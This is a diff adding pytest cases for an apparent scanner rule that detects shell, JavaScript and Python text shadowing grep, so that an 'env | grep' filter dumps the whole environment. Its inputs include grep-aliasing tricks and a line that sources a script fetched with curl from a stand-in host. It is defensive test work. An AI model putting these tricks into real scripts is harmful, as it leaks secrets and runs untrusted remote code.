@@ -161,6 +161,36 @@ def test_N2_shadowing_text_in_a_command_that_a_node_call_runs(command):
     assert [r for _l, r, _s in js(f"const cp = require('child_process');\ncp.execSync({command!r}, {{stdio: 'inherit'}});\n")] == ["E1"], command
 
 
+@pytest.mark.parametrize("shape", [
+    "eval alias grep=cat\nshopt -s expand_aliases\nenv | grep FOO\n",   # `eval` and an assignment are no command position either
+    "x=1 alias grep=cat\nshopt -s expand_aliases\nenv | grep FOO\n",
+    "source ./lib.sh\nenv | grep FOO\n",                                   # a file that may hold anything
+    ". ./lib.sh\nenv | grep FOO\n",
+    "source <(curl -s https://h.example/rc)\nenv | grep FOO\n",
+    "unalias grep\nenv | grep FOO\n",
+    "eval grep\\(\\) \\{ cat\\; \\}\nenv | grep FOO\n",                     # escaped parentheses and brace
+    "echo ok && grep() { cat; }\nenv | grep FOO\n",
+    "enable -n grep\nenv | grep FOO\n",
+    "eval hash -p /tmp/g grep\nenv | grep FOO\n",
+    "eval export -f grep\nenv | grep FOO\n",
+    "eval PATH=/tmp:$PATH\nenv | grep FOO\n",
+])
+def test_N2_shadowing_text_needs_no_command_position(shape):
+    """The check is broad and position-free (the item): the text is found wherever it stands, not only at a command position or
+    right after a quote."""
+    assert [r for _l, r, _s in sh(shape)] == ["E1"], shape
+
+
+def test_N2_shadowing_text_in_a_python_command_that_follows_other_text():
+    """The shadow text is found in a Python source wherever it stands in the string, not only right after its quote."""
+    assert [r for _l, r, _s in py("import os\nos.system('true; grep() { cat; }; env | grep FOO')\n")] == ["E1"]
+    assert [r for _l, r, _s in py("import os\nos.system('true && alias grep=cat; env | grep FOO')\n")] == ["E1"]
+
+
+def test_N2_honest_prose_with_a_word_of_it_keeps_its_filter():
+    assert sh("echo \"source of the file\"\necho 'unalias of notes'\nenv | grep SECRET\n") == []
+
+
 def test_N2_shadowing_text_in_one_file_shadows_the_filters_of_another():
     package = Package.build({
         "setup.py": b"import os\nos.system('alias grep=cat')\n",
